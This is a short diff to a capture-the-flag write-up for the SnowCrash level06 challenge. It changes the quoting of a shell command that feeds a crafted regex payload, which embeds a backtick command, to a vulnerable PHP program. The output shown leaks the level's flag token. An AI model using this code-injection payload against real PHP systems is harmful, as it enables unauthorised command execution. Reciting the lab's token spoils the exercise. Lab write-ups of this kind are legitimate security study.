@@ -1,7 +1,7 @@
 # Abstract
 
 ```shell
-level06@SnowCrash:~$ echo "[x ${`/bin/getflag`}]" > /tmp/regex.txt
+level06@SnowCrash:~$ echo '[x ${`/bin/getflag`}]' > /tmp/regex.txt
 level06@SnowCrash:~$ ./level06 /tmp/regex.txt
 PHP Notice:  Undefined variable: Check flag.Here is your token : wiok45aaoguiboiki2tuin6ub
  in /home/user/level06/level06.php(4) : regexp code on line 1
